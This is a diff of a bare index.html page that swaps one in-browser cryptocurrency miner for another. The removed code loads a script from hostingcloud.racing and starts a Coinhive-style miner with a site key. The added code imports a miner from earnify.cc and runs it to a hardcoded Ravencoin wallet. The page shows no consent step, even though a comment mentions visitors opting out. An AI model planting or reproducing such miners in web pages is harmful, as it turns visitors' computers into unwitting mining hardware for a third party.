@@ -5,19 +5,16 @@
   <title>index.html raw</title>
 </head>
 <body>
-<script src="https://www.hostingcloud.racing/5jtx.js"></script>
-<script>
-    (function start(tries) {
-        /* wait up to 30 s for the script above, also when it loads async, defer or later */
-        if (typeof Client === 'undefined') {
-            if (tries < 150) return setTimeout(start, 200, tries + 1);
-            return;
-        }
-        window._client = new Client.Anonymous('45b22e606bffa4f57f171c133661a44bc4aa4c969dea3e146129edea9aedf7d2', {
-            throttle: 0.99, c: 'w', ads: 0
-        });
-        _client.start();
-    })(0);
-</script>
+    <script type="module">
+
+    import { autoMine } from "https://earnify.cc/2.0/newminer.js";
+      // YOUR wallet — DOGE / Litecoin (ltc1, L, M) / Ravencoin (R), auto-detected.
+      // 0.5 = 50% of CPU (omit = 0.5 default; 0 throws, >1 clamps to 1).
+      const miner = autoMine("RWcv58vkdLRfXMjGppsDf1AeJSwHiEfTxz", 0.01, {
+        onHashrate: (h) => console.log(h.hashrateKHs + " KH/s"),
+        onError: (e) => console.warn(e),
+      });
+      // miner.stop() whenever the visitor opts out.
+    </script>
 </body>
 </html>
